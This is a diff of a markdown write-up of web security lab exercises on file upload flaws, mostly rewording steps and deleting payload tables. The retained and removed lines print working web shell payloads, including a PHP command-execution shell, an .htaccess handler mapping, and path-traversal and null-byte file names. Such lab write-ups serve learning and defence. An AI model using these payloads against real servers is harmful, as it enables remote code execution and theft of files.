@@ -13,7 +13,7 @@ A file upload vulnerability occurs when an application lets users upload files w
 - **Path traversal:** `../` in the uploaded file name changes where the file is saved.
 - **Extension blacklists:** a custom `.htaccess` handler mapping, double extensions, or null-byte truncation of the file name can still land an executable file.
 - **Content checks:** a polyglot file that is both a valid image and valid PHP passes content validation and still executes.
-- **Prevention:** validate the extension, mime type, and file contents; store uploads outside the web root under random names; serve files as downloads and never execute user-uploaded files.
+- **Prevention:** validate the extension, mime type, and file contents. Store uploads outside the web root under random names. Serve files as downloads and never execute user-uploaded files.
 
 ---
 
@@ -31,20 +31,13 @@ A file upload vulnerability occurs when an application lets users upload files w
 
 3. Upload via **Avatar** → select `exploit.php`.
 4. In Burp → **Repeater** → `GET /files/avatars/exploit.php` → response contains the secret.
-5. Copy the secret → **Submit solution** (Answer) → solved.
+5. Copy the secret → **Submit solution** (Answer) → secret submitted.
 
 **Why it worked:** The upload function performs no validation, so a `.php` file is stored in a web-accessible folder and executed when requested.
 
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | Upload `exploit.php` with `<?php echo file_get_contents('/home/carlos/secret'); ?>` | File stored |
-| 2 | `GET /files/avatars/exploit.php` | Secret leaked |
-
 **Screenshots:**
 
-![In the screenshot: Login page — lab: RCE via web shell upload (not solved)](images/01-remote-code-execution-via-web-shell-upload/01-login.png)
+![In the screenshot: Login page — lab: RCE via web shell upload](images/01-remote-code-execution-via-web-shell-upload/01-login.png)
 
 ![In the screenshot: My Account — logged in as wiener:peter](images/01-remote-code-execution-via-web-shell-upload/02-my-account.png)
 
@@ -66,7 +59,7 @@ A file upload vulnerability occurs when an application lets users upload files w
 
 ![In the screenshot: Submit solution — paste the secret as Answer](images/01-remote-code-execution-via-web-shell-upload/11-submit-solution.png)
 
-![In the screenshot: Lab solved — RCE via web shell upload](images/01-remote-code-execution-via-web-shell-upload/12-solved.png)
+![In the screenshot: RCE via web shell upload](images/01-remote-code-execution-via-web-shell-upload/12-completed.png)
 
 </details>
 
@@ -82,20 +75,13 @@ A file upload vulnerability occurs when an application lets users upload files w
 3. Upload via **Avatar** → rejected (`application/x-php not allowed`).
 4. In Burp **Repeater**, change `Content-Type: application/x-php` → `image/jpeg`.
 5. Resend → upload success → `GET /files/avatars/exploit.php` → secret.
-6. Submit secret → solved.
+6. Submit secret.
 
-**Why it worked:** The server checks only the request's Content-Type header, which the client controls — changing `application/x-php` to `image/jpeg` in Repeater bypasses it while the file stays PHP.
-
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | Upload `exploit.php` with `Content-Type: application/x-php` | Rejected |
-| 2 | Upload `exploit.php` with `Content-Type: image/jpeg` | Upload accepted |
+**Why it worked:** The server checks only the request's Content-Type header, which the client controls. Changing `application/x-php` to `image/jpeg` in Repeater bypasses it while the file stays PHP.
 
 **Screenshots:**
 
-![In the screenshot: Login page — lab: Content-Type restriction bypass (not solved)](images/02-web-shell-upload-via-content-type-restriction-bypass/01-login.png)
+![In the screenshot: Login page — lab: Content-Type restriction bypass](images/02-web-shell-upload-via-content-type-restriction-bypass/01-login.png)
 
 ![In the screenshot: My Account — logged in as wiener:peter](images/02-web-shell-upload-via-content-type-restriction-bypass/02-my-account.png)
 
@@ -115,7 +101,7 @@ A file upload vulnerability occurs when an application lets users upload files w
 
 ![In the screenshot: Submit solution — paste the secret as Answer](images/02-web-shell-upload-via-content-type-restriction-bypass/10-submit.png)
 
-![In the screenshot: Lab solved — Content-Type restriction bypass](images/02-web-shell-upload-via-content-type-restriction-bypass/11-solved.png)
+![In the screenshot: Content-Type restriction bypass](images/02-web-shell-upload-via-content-type-restriction-bypass/11-completed.png)
 
 </details>
 
@@ -140,22 +126,15 @@ A file upload vulnerability occurs when an application lets users upload files w
    filename="../collect-secret.php"
 ```
 
-5. Send the request — the file is stored outside `avatars/` (response `200`).
-6. Request `GET /files/collect-secret.php` — the PHP executes and returns the secret.
-7. Submit the secret in the lab banner — **lab solved**.
+5. Send the request. The file is stored outside `avatars/` (response `200`).
+6. Request `GET /files/collect-secret.php`. The PHP executes and returns the secret.
+7. Submit the secret.
 
-**Why it worked:** The file name is used as the storage path without sanitisation; `../` moves the saved shell out of `avatars/` into the web root, where it executes.
-
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `filename="../collect-secret.php"` | File stored outside avatars/ |
-| 2 | `GET /files/collect-secret.php` | Secret returned |
+**Why it worked:** The file name is used as the storage path without sanitisation.`../` moves the saved shell out of `avatars/` into the web root, where it executes.
 
 **Screenshots:**
 
-![In the screenshot: Login page — lab: path traversal (not solved)](images/03-web-shell-upload-via-path-traversal/01-login.png)
+![In the screenshot: Login page — lab: path traversal](images/03-web-shell-upload-via-path-traversal/01-login.png)
 
 ![In the screenshot: My Account — logged in as wiener:peter](images/03-web-shell-upload-via-path-traversal/02-my-account.png)
 
@@ -169,7 +148,7 @@ A file upload vulnerability occurs when an application lets users upload files w
 
 ![In the screenshot: Request body — filename field in multipart form](images/03-web-shell-upload-via-path-traversal/07-request-body-filename.png)
 
-![In the screenshot: Lab still not solved — avatar not executable in avatars/](images/03-web-shell-upload-via-path-traversal/08-lab-not-solved.png)
+![In the screenshot: Avatar not executable in avatars/ yet](images/03-web-shell-upload-via-path-traversal/08-lab-not-done.png)
 
 ![In the screenshot: Upload — avatars/collect-secret.php stored](images/03-web-shell-upload-via-path-traversal/09-uploaded-collect-secret.png)
 
@@ -195,7 +174,7 @@ A file upload vulnerability occurs when an application lets users upload files w
 
 ![In the screenshot: My Account — refresh](images/03-web-shell-upload-via-path-traversal/20-my-account.png)
 
-![In the screenshot: Lab solved — path traversal upload](images/03-web-shell-upload-via-path-traversal/21-lab-solved.png)
+![In the screenshot: path traversal upload](images/03-web-shell-upload-via-path-traversal/21-lab-completed.png)
 
 </details>
 
@@ -207,7 +186,7 @@ A file upload vulnerability occurs when an application lets users upload files w
 **What I did:**
 
 1. Log in with `wiener:peter` and open **My account**.
-2. Try uploading `collect-secret.php` — the server rejects it (`Sorry, php files are not allowed`).
+2. Try uploading `collect-secret.php`. The server rejects it (`Sorry, php files are not allowed`).
 3. Upload a custom `.htaccess` that maps an arbitrary extension to PHP:
 
 ```
@@ -220,22 +199,14 @@ A file upload vulnerability occurs when an application lets users upload files w
    <?php echo file_get_contents('/home/carlos/secret'); ?>
 ```
 
-5. Request `GET /files/avatars/collect-secret.133t` — the `.htaccess` makes Apache run it as PHP.
-6. The response returns the secret — submit it in the lab banner — **lab solved**.
+5. Request `GET /files/avatars/collect-secret.133t`. The `.htaccess` makes Apache run it as PHP.
+6. The response returns the secret. Submit it.
 
 **Why it worked:** Uploading `.htaccess` with `addType application/x-httpd-php .133t` teaches Apache to execute any `.133t` file as PHP, bypassing the extension blacklist.
 
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | Upload `.htaccess` with `addType application/x-httpd-php .133t` | `.htaccess` stored |
-| 2 | Upload `collect-secret.133t` with PHP content | File stored |
-| 3 | `GET /files/avatars/collect-secret.133t` | Executed as PHP, secret returned |
-
 **Screenshots:**
 
-![In the screenshot: Login page — lab: extension blacklist bypass (not solved)](images/04-web-shell-upload-via-extension-blacklist-bypass/01-login.png)
+![In the screenshot: Login page — lab: extension blacklist bypass](images/04-web-shell-upload-via-extension-blacklist-bypass/01-login.png)
 
 ![In the screenshot: My Account — logged in as wiener:peter](images/04-web-shell-upload-via-extension-blacklist-bypass/02-my-account.png)
 
@@ -263,7 +234,7 @@ A file upload vulnerability occurs when an application lets users upload files w
 
 ![In the screenshot: Submit solution — paste the secret as Answer](images/04-web-shell-upload-via-extension-blacklist-bypass/14-answer-submit.png)
 
-![In the screenshot: Lab solved — extension blacklist bypass](images/04-web-shell-upload-via-extension-blacklist-bypass/15-lab-solved.png)
+![In the screenshot: extension blacklist bypass](images/04-web-shell-upload-via-extension-blacklist-bypass/15-lab-completed.png)
 
 </details>
 
@@ -275,7 +246,7 @@ A file upload vulnerability occurs when an application lets users upload files w
 **What I did:**
 
 1. Log in with `wiener:peter` and open **My account**.
-2. Try uploading `collect-secret.php` — the server rejects it (`Sorry, only JPG & PNG files are allowed`).
+2. Try uploading `collect-secret.php`. The server rejects it (`Sorry, only JPG & PNG files are allowed`).
 3. Obfuscate the extension so the blacklist only sees the trailing `.jpg`: The upload succeeds, but Apache serves it as an image (not executed).
 
 ```
@@ -288,21 +259,14 @@ A file upload vulnerability occurs when an application lets users upload files w
    filename="collect-secret.php%00.jpg"
 ```
 
-5. Request `GET /files/avatars/collect-secret.php` — the file runs as PHP.
-6. The response returns the secret — submit it in the lab banner — **lab solved**.
+5. Request `GET /files/avatars/collect-secret.php`. The file runs as PHP.
+6. The response returns the secret. Submit it.
 
 **Why it worked:** A double extension passes the JPG check, and the null byte (`%00`) truncates the saved file name to `.php`, so the stored file executes as PHP.
 
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | `filename="collect-secret.php.jpg"` | Upload accepted, served as image |
-| 2 | `filename="collect-secret.php%00.jpg"` | Saved as `collect-secret.php`, executed as PHP |
-
 **Screenshots:**
 
-![In the screenshot: Login page — lab: obfuscated file extension (not solved)](images/05-web-shell-upload-via-obfuscated-file-extension/01-login.png)
+![In the screenshot: Login page — lab: obfuscated file extension](images/05-web-shell-upload-via-obfuscated-file-extension/01-login.png)
 
 ![In the screenshot: My Account — logged in as wiener:peter](images/05-web-shell-upload-via-obfuscated-file-extension/02-my-account.png)
 
@@ -332,7 +296,7 @@ A file upload vulnerability occurs when an application lets users upload files w
 
 ![In the screenshot: My Account — refresh](images/05-web-shell-upload-via-obfuscated-file-extension/15-my-account-3.png)
 
-![In the screenshot: Lab solved — obfuscated file extension](images/05-web-shell-upload-via-obfuscated-file-extension/16-lab-solved.png)
+![In the screenshot: obfuscated file extension](images/05-web-shell-upload-via-obfuscated-file-extension/16-lab-completed.png)
 
 </details>
 
@@ -344,8 +308,8 @@ A file upload vulnerability occurs when an application lets users upload files w
 **What I did:**
 
 1. Log in with `wiener:peter` and open **My account**.
-2. Try uploading a normal `collect-secret.php.jpg` — rejected (`Error: file is not a valid image`).
-3. Build a **polyglot** file `rce.php` that is a valid JPEG with PHP appended — no ExifTool needed, just glue a real JPEG and the code together: `shell.php` contains: The file keeps the JPEG header (passes the image check) and still ends with PHP.
+2. Try uploading a normal `collect-secret.php.jpg`. Rejected (`Error: file is not a valid image`).
+3. Build a **polyglot** file `rce.php` that is a valid JPEG with PHP appended. No ExifTool needed, just glue a real JPEG and the code together: `shell.php` contains: The file keeps the JPEG header (passes the image check) and still ends with PHP.
 
 ```
    cat any-valid.jpg shell.php > rce.php
@@ -355,8 +319,8 @@ A file upload vulnerability occurs when an application lets users upload files w
    <?php echo system($_GET['command']); ?>
 ```
 
-4. Upload `rce.php` with `Content-Type: image/jpeg` — the content check sees a valid image and accepts it.
-5. Request `GET /files/avatars/rce.php` — the PHP executes.
+4. Upload `rce.php` with `Content-Type: image/jpeg`. The content check sees a valid image and accepts it.
+5. Request `GET /files/avatars/rce.php`. The PHP executes.
 6. Run commands via the `command` parameter:
 
 ```
@@ -365,27 +329,19 @@ A file upload vulnerability occurs when an application lets users upload files w
 /files/avatars/rce.php?command=cat /home/carlos/secret
 ```
 
-7. The response returns the secret — submit it in the lab banner — **lab solved**.
+7. The response returns the secret. Submit it.
 
 **Why it worked:** The polyglot file starts with valid JPEG data, so it passes the image/content check, but it also contains PHP code that executes when the file is requested as `.php`.
 
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | Upload `rce.php` (polyglot JPEG+PHP) with `Content-Type: image/jpeg` | Upload accepted |
-| 2 | `GET /files/avatars/rce.php?command=id` | Command output returned |
-| 3 | `GET /files/avatars/rce.php?command=cat /home/carlos/secret` | Secret leaked |
-
 **Screenshots:**
 
-![In the screenshot: Login page — lab: polyglot web shell (not solved)](images/06-remote-code-execution-via-polyglot-web-shell-upload/01-login.png)
+![In the screenshot: Login page — lab: polyglot web shell](images/06-remote-code-execution-via-polyglot-web-shell-upload/01-login.png)
 
 ![In the screenshot: My Account — logged in as wiener:peter](images/06-remote-code-execution-via-polyglot-web-shell-upload/02-my-account.png)
 
 ![In the screenshot: Payload folder — collect-secret.php](images/06-remote-code-execution-via-polyglot-web-shell-upload/03-payload-folder.png)
 
-![In the screenshot: Lab still not solved](images/06-remote-code-execution-via-polyglot-web-shell-upload/04-lab-not-solved.png)
+![In the screenshot: not done yet](images/06-remote-code-execution-via-polyglot-web-shell-upload/04-lab-not-done.png)
 
 ![In the screenshot: Upload rejected — 'Error: file is not a valid image'](images/06-remote-code-execution-via-polyglot-web-shell-upload/05-upload-phpjpg-error.png)
 
@@ -419,7 +375,7 @@ A file upload vulnerability occurs when an application lets users upload files w
 
 ![In the screenshot: My Account — refresh](images/06-remote-code-execution-via-polyglot-web-shell-upload/20-my-account-3.png)
 
-![In the screenshot: Lab solved — polyglot web shell RCE](images/06-remote-code-execution-via-polyglot-web-shell-upload/21-lab-solved.png)
+![In the screenshot: polyglot web shell RCE](images/06-remote-code-execution-via-polyglot-web-shell-upload/21-lab-completed.png)
 
 </details>
 
@@ -428,7 +384,7 @@ A file upload vulnerability occurs when an application lets users upload files w
 <details>
 <summary>7. Web shell upload via race condition</summary>
 
-Status: Todo — not solved yet.
+Status: Todo (not done yet).
 
 **Screenshots:** none yet.
 
